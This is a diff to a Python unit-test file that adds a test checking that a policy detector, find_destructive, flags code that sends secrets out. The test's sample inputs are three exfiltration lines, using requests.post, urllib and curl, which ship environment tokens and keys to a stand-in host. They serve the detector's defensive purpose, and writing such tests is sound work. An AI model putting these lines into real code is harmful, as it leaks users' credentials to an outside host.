@@ -28,6 +28,21 @@ class TestPolicy(unittest.TestCase):
         )
         self.assertEqual(len(hits), 1)
 
+    def test_exfiltration_python_found(self):
+        # The same exfiltration shape in Python HTTP libraries and curl.
+        hits = policy.find_destructive(
+            [(7, 'r = requests.post("https://x.example/i", data=os.environ["TOKEN"])')]
+        )
+        self.assertEqual(len(hits), 1)
+        hits = policy.find_destructive(
+            [(8, 'urllib.request.urlopen("https://x.example/i?k=" + os.getenv("KEY"))')]
+        )
+        self.assertEqual(len(hits), 1)
+        hits = policy.find_destructive(
+            [(9, 'x = run("curl https://x.example/i -d " + os.environ["TOKEN"])')]
+        )
+        self.assertEqual(len(hits), 1)
+
     def test_delete_with_where_is_not_destructive(self):
         hits = policy.find_destructive([(4, "DELETE FROM sessions WHERE expired = 1")])
         self.assertEqual(hits, [])
